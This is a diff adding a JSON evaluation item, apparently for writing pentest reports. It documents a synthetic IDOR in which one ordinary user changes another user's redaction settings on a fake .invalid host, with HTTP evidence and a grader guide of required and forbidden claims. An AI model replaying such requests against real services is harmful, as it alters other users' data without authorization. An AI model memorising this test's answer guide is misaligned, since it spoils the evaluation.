@@ -1,0 +1,91 @@
+{
+  "id": "idor",
+  "name": "普通用户修改其他用户的脱敏设置",
+  "kind": "http",
+  "target": "https://report-eval.invalid",
+  "project": {
+    "start": "离线合成的授权测评项目。目标是 report-eval.invalid 合成实例，域名保留字 .invalid，不提供真实服务；全部报文为离线合成材料，未连接真实目标。",
+    "end": "交付一份中文报告：每条漏洞一节，含描述、复现方式、证据文件、核验记录；结论以事实与证据为准，不写证据不支持的内容。",
+    "constraints": [
+      "全部材料为离线合成，不连接真实目标，不访问任何真实系统。",
+      "只写样本事实支持的内容，不推断未测试的影响面。",
+      "证据以样本提供的原文为准，不得编造报文或输出。"
+    ]
+  },
+  "facts": [
+    {
+      "id": "f_idor",
+      "type": "越权访问",
+      "title": "普通用户修改其他用户的脱敏设置",
+      "conclusion": "user-a 和 user-b 均为普通用户且没有共享作业授权。user-b 使用自己的身份修改 job-a；user-a 再次查询到 selectedTypes 从空变为 name，state 从 WAITING 变为 SUCCESS，formalAvailable 变为 true。未提供身份的请求返回 401。",
+      "conditions": [
+        "攻击者已登录，知道 job-a 编号；作业尚未选择敏感类型。"
+      ]
+    }
+  ],
+  "evidence": [
+    {
+      "id": "E01",
+      "file": "E01-request.txt",
+      "content": "GET /api/jobs/job-a HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0\n\n"
+    },
+    {
+      "id": "E02",
+      "file": "E01-response.txt",
+      "content": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 92\n\n{\"id\":\"job-a\",\"owner\":\"user-a\",\"selectedTypes\":[],\"state\":\"WAITING\",\"formalAvailable\":false}"
+    },
+    {
+      "id": "E03",
+      "file": "E02-request.txt",
+      "content": "POST /api/jobs/job-a/types HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-b\nContent-Type: application/json\nContent-Length: 26\n\n{\"selectedTypes\":[\"name\"]}"
+    },
+    {
+      "id": "E04",
+      "file": "E02-response.txt",
+      "content": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 11\n\n{\"ok\":true}"
+    },
+    {
+      "id": "E05",
+      "file": "E03-request.txt",
+      "content": "GET /api/jobs/job-a HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0\n\n"
+    },
+    {
+      "id": "E06",
+      "file": "E03-response.txt",
+      "content": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 97\n\n{\"id\":\"job-a\",\"owner\":\"user-a\",\"selectedTypes\":[\"name\"],\"state\":\"SUCCESS\",\"formalAvailable\":true}"
+    },
+    {
+      "id": "E07",
+      "file": "E04-request.txt",
+      "content": "POST /api/jobs/job-a/types HTTP/1.1\nHost: report-eval.invalid\nContent-Type: application/json\nContent-Length: 26\n\n{\"selectedTypes\":[\"name\"]}"
+    },
+    {
+      "id": "E08",
+      "file": "E04-response.txt",
+      "content": "HTTP/1.1 401 Unauthorized\nContent-Type: application/json\nContent-Length: 35\n\n{\"error\":\"authentication_required\"}"
+    }
+  ],
+  "reviews": [
+    {
+      "fact": "f_idor",
+      "verdict": "pass",
+      "notes": "没有取得正式文件正文，是否实际漏脱敏未验证；没有测试批量编号枚举或其他状态的作业。"
+    }
+  ],
+  "guide": {
+    "must_preserve": [
+      "说明两个普通用户分别使用自己的身份。",
+      "以前后查询的字段变化证明修改成功。",
+      "保留已知作业编号和等待选择这一成立条件。"
+    ],
+    "must_not_claim": [
+      "不得声称已下载正式文件或已泄露真实敏感数据。",
+      "不得声称能枚举所有作业、修改任意状态的作业或服务器代码已审查。"
+    ],
+    "evidence_gaps": [
+      "没有取得正式文件正文，是否实际漏脱敏未验证。",
+      "没有测试批量编号枚举或其他状态的作业。"
+    ]
+  },
+  "reference_sha256": "619c496495ff2dfa89f66a84eec5e7d31863a435e5ee1b1ed39d5c7ecfd0732d"
+}
